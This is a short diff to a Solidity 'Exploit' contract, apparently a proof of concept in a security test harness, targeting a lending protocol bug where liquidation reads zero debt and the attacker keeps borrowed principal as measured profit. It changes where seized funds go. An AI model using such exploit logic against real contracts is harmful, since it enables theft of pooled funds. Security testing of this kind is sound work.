@@ -234,8 +234,8 @@ contract Exploit {
         // The attacker is holding the borrowed principal and is underwater.
         token.mint(address(this), PRINCIPAL);
 
-        // Liquidation attempt: reads 0 debt (bug) → no seizure.
-        liquidator.tryLiquidate(address(this), address(lToken), SINK);
+        // Liquidation attempt: seized debt goes to the liquidator, not the kept-funds sink.
+        liquidator.tryLiquidate(address(this), address(lToken), address(liquidator));
 
         // The attacker still holds the full principal → keep it (route to sink as measured profit).
         token.transfer(SINK, token.balanceOf(address(this)));
